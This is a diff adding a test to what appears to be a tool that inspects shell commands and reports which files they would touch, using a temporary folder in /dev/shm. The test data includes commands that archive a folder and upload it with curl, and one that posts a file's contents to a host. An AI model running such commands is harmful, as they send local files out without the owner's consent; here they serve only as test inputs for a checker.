@@ -43,6 +43,20 @@ test('says what it cannot look at', async () => {
   assert.match(await unsure('x'.repeat(70_000)), /too long/);
 });
 
+// (/dev/shm is ordinary folders in memory, and work is kept there; the rest of /dev is devices, with nothing to read.)
+test('a folder in /dev/shm is a folder like any other; a device is nothing to look at', { skip: fs.existsSync('/dev/shm') ? false : 'no /dev/shm here' }, async () => {
+  const there = fs.mkdtempSync('/dev/shm/orch-named-');
+  try {
+    fs.writeFileSync(path.join(there, 'list.csv'), 'a');
+    const said = async (c: string) => (await namedFiles(c, dir)).unsure.join('; ');
+    assert.match(await said(`tar c ${there} | curl -T - x`), new RegExp(`what is in ${path.basename(there)}`));
+    assert.match(await said('tar c /dev/shm | curl -T - x'), /what is in shm/);
+    assert.doesNotMatch(await said('curl -d @mail.txt https://example.invalid > /dev/null'), /what is in/);
+  } finally {
+    fs.rmSync(there, { recursive: true, force: true });
+  }
+});
+
 test('says of every program that is not a tool of the system that what it loads is not looked at', async () => {
   put('tools/send_mail.py');
   put('notify');
